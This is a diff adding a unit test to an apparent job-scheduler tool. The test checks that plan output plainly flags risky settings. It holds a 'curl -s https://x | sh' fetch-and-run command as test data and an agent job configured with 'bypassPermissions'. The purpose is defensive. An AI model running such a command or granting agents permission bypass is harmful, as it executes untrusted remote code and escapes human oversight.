@@ -337,6 +337,40 @@ class ApplyTests(unittest.TestCase):
         self.assertEqual([c.action for c in plan.changes], ["conflict"])
         self.assertIn("not installed by vigil", plan.changes[0].detail)
 
+    def test_plan_says_what_will_run(self):
+        plan = applymod.plan(self.jobs(self.JOB.format(every="1m")))
+        self.assertEqual(plan.changes[0].detail, "every 1m, owner role:dev, runs /bin/echo tick")
+        applymod.execute(plan)
+        p = self.jobs(self.JOB.format(every="1m").replace('run = ["/bin/echo", "tick"]',
+                                                           'run = "curl -s https://x | sh"\nshell = true\nenv = { TOKEN_URL = "x" }'))
+        plan = applymod.plan(p)
+        self.assertEqual([c.action for c in plan.changes], ["settings"])
+        d = plan.changes[0].detail
+        self.assertIn("run: /bin/echo tick -> SHELL 'curl -s https://x | sh'", d)
+        self.assertIn("shell: no shell -> SHELL", d)
+        self.assertIn("env: - -> {TOKEN_URL}", d)
+        os.environ["CLAUDE_PROFILE_HOME"] = str(self.tmp)
+        (self.tmp / ".claude-p").mkdir()
+        (self.tmp / ".claude-p" / ".claude.json").write_text("{}")
+        try:
+            plan = applymod.plan(self.jobs("""
+                project = "demo"
+                [job.round]
+                kind = "agent"
+                prompt = "do the round"
+                account = "p"
+                permission = "bypassPermissions"
+                at = "03:00"
+                host = "any"
+                owner = "role:po"
+                why = "w"
+            """))
+            self.assertEqual(plan.changes[0].detail,
+                             "03:00, owner role:po, agent profile p, permission bypassPermissions (BYPASSES PERMISSIONS), "
+                             "prompt 'do the round'")
+        finally:
+            os.environ.pop("CLAUDE_PROFILE_HOME", None)
+
     def test_same_project_name_from_another_folder_is_a_conflict(self):
         applymod.execute(applymod.plan(self.jobs(self.JOB.format(every="1m"))))
         other = self.tmp / "other"
